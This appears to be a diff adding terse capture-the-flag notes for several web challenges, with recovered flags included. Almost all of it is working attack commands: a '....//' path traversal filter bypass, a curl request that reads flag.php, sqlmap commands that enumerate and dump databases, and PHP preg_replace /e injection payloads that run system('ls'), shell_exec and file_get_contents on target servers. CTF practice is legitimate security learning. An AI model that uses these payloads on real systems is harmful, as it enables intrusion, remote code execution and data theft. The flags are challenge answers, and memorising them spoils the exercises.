@@ -1,0 +1,45 @@
+/local?image_name=//....//....//....//....//tmp/flag   -file filter bypass
+CTF{0caec419d3ad1e1f052f06bae84d9106b77d166aae899c6dbe1355d10a4ba854}
+
+
+- alien
+curl -X POST -d 'start=/var/www/html/flag.php' 'http://34.89.248.39:30920/?start=' 
+ctf{b513ef6d1a5735810bca608be42bda8ef28840ee458df4a3508d25e4b706134d}
+
+
+
+-dataleak
+sqlmap -u "http://34.185.184.46:30787/user?id=1" --dbs --batch 
+sqlmap -u "http://34.159.29.164:31312/user?id=1" -D public --tables --batch
+sqlmap -u "http://34.185.184.46:30787/user?id=1" -D public -T 'ctf{57b23475b9b02093a9eb5d7df5f07957e2b2dc724443d6b08961fbe3387' --dump --batch 
+
+
+
+
+-substitute
+if we use the /e in the pattern which makes php excute the replacement string as code
+/e : 
+/?vector=/Admin/e&replace=system('ls') 
+?vector=/Admin/e&replace=system('cat here_we_dont_have_flag/flag.txt')
+CTF{92b435bcd2f70aa18c38cee7749583d0adf178b2507222cf1c49ec95bd39054c}
+
+
+
+
+
+
+
+
+curls: 
+
+1.curl --get --data-urlencode 'vector=/.*/e' \
+     --data-urlencode 'replace=implode("\n",scandir("/var/www/html"))' \
+     'http://34.107.76.243:32409/' -i
+
+2.curl --get --data-urlencode 'vector=/.*/e' \
+     --data-urlencode 'replace=shell_exec("find /home /var /tmp /root -maxdepth 4 -type f -iname \"*flag*\" 2>/dev/null")' \
+     'http://34.107.76.243:32409/' -i
+
+3.curl --get --data-urlencode 'vector=/.*/e' \
+     --data-urlencode 'replace=file_get_contents("/var/www/html/here_we_dont_have_flag/flag.txt")' \
+     'http://34.107.76.243:32409/' -i
